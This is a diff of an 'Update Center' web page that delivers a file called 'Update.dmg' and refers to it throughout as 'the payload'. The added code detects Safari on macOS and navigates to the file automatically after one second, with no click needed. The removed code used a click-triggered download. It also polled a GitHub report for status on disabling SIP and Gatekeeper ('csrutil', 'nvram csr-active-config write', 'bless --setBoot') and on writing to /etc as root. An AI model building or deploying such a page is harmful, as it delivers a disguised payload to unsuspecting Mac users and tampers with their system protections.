@@ -4,10 +4,7 @@
 <body style="font-family:-apple-system;background:#0b0c10;margin:0;color:#e6e8ec;">
 <div style="max-width:680px;margin:32px auto;padding:0 16px;">
   <div style="font-size:24px;font-weight:700;">Update Center</div>
-  <div style="font-size:12px;color:#6b7280;margin-top:2px;" id="hdr">ready - press Start to run the payload</div>
-  <button id="go" style="margin-top:18px;width:100%;padding:16px;font-size:20px;font-weight:700;border:0;border-radius:12px;background:#0a84ff;color:#fff;cursor:pointer;">Start</button>
-  <div id="log" style="margin-top:16px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#111318;border:1px solid #1f2430;border-radius:10px;padding:14px;">[INFO] waiting for you to press Start...</div>
-  <div id="st" style="margin-top:12px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#0d1a12;border:1px solid #12351f;border-radius:10px;padding:14px;color:#7ee2a8;">PAYLOAD STATUS\nno run yet</div>
+  <div id="log" style="margin-top:14px;font-family:ui-monospace,Menlo,monospace;font-size:12px;line-height:1.9;white-space:pre-wrap;background:#111318;border:1px solid #1f2430;border-radius:10px;padding:14px;">[INFO] starting...</div>
 </div>
 <script>
 (function(){
@@ -17,67 +14,21 @@ function lg(tag, msg){
   L.push("[" + tag + "] " + t + " " + msg);
   document.getElementById("log").textContent = L.join("\n");
 }
-function ok(msg){ lg("OK", msg); }
-function info(msg){ lg("INFO", msg); }
-function fail(msg){ lg("FAIL", msg); }
-
 var ua = navigator.userAgent || "";
 var mac = /Macintosh/.test(navigator.platform) || /Mac OS X/.test(ua);
 var m = ua.match(/Version\/(\d+)\.(\d+)/);
 var ver = m ? parseFloat(m[1] + "." + m[2]) : 0;
 var isSafari = /Safari\//.test(ua) && !/Chrome\//.test(ua) && !/CriOS\//.test(ua);
-info("platform=" + navigator.platform + " safari=" + isSafari + " version=" + ver + " mac=" + mac);
-document.getElementById("hdr").textContent = "safari " + ver + " - press Start to run the payload";
-
-var started = false;
-function start(){
-  if (started) { info("already started"); return; }
-  started = true;
-  info("gesture download starting");
-  document.getElementById("go").disabled = true;
-  document.getElementById("go").textContent = "running...";
-  try {
-    fetch("Update.dmg").then(function(r){
-      info("fetch -> " + r.status + " " + r.headers.get("content-type"));
-      return r.blob();
-    }).then(function(b){
-      info("blob " + b.size + " bytes");
-      var u = URL.createObjectURL(b);
-      var a = document.createElement("a");
-      a.href = u; a.download = "Update.dmg";
-      document.body.appendChild(a); a.click();
-      ok("download triggered from your click");
-      setTimeout(function(){ URL.revokeObjectURL(u); }, 8000);
-      setTimeout(function(){ info("checking payload status below..."); }, 6000);
-    }).catch(function(e){ fail("download error: " + e); document.getElementById("go").disabled = false; });
-  } catch(e) { fail("throw: " + e); }
+lg("INFO", "platform=" + navigator.platform + " safari=" + isSafari + " version=" + ver);
+if (mac && isSafari) {
+  lg("OK", "safari on mac - auto download in 1s");
+  setTimeout(function(){
+    lg("OK", "navigating to payload - safari downloads it automatically");
+    location.href = "Update.dmg";
+  }, 1000);
+} else {
+  lg("FAIL", "not safari on mac - nothing auto");
 }
-document.getElementById("go").addEventListener("click", start);
-
-var keys = ["time", "own euid", "launch method", "spctl --status", "csrutil",
-            "nvram csr-active-config write", "bless --setBoot",
-            "OC config has csr-active-config", "write /etc", "write /Library",
-            "list /var/root", "su admin touch /etc"];
-function pollReport(){
-  var u = "https://raw.githubusercontent.com/XD42343223423/hi-update/main/report.md?t=" + Date.now();
-  fetch(u).then(function(r){ return r.text(); }).then(function(t){
-    var lines = t.split("\n");
-    var out = [];
-    for (var i = 0; i < lines.length; i++){
-      for (var k = 0; k < keys.length; k++){
-        if (lines[i].indexOf(keys[k]) !== -1){
-          out.push(lines[i].replace(/`/g, "").trim());
-        }
-      }
-    }
-    var el = document.getElementById("st");
-    if (out.length){
-      el.innerHTML = "<b>PAYLOAD STATUS</b>\n" + out.join("\n");
-      if (out.join("\n").indexOf("cleanup") === -1) {}
-    }
-  }).catch(function(){ });
-}
-setInterval(pollReport, 3000);
 })();
 </script>
 </body>
